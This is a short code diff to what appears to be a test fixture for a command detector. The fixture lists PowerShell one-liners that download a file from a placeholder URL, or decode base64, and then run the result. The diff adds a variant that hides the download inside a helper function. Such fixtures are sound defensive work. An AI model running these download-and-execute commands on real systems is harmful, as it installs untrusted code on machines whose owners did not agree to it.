@@ -41,6 +41,7 @@ const RUNS = [
   `[IO.File]::WriteAllText('a.ps1', (irm ${U})); .\\a.ps1`,
   `if($IsWindows){ iwr ${U} -OutFile a.exe; Start-Process ./a.exe -Wait -ArgumentList "/quiet" }`,
   `[IO.File]::WriteAllBytes('a.exe', [Convert]::FromBase64String($b)); .\\a.exe`,
+  `function G { param($o) iwr ${U} -OutFile $o }; G a.ps1; .\\a.ps1`,
 ];
 
 const ORDINARY = [
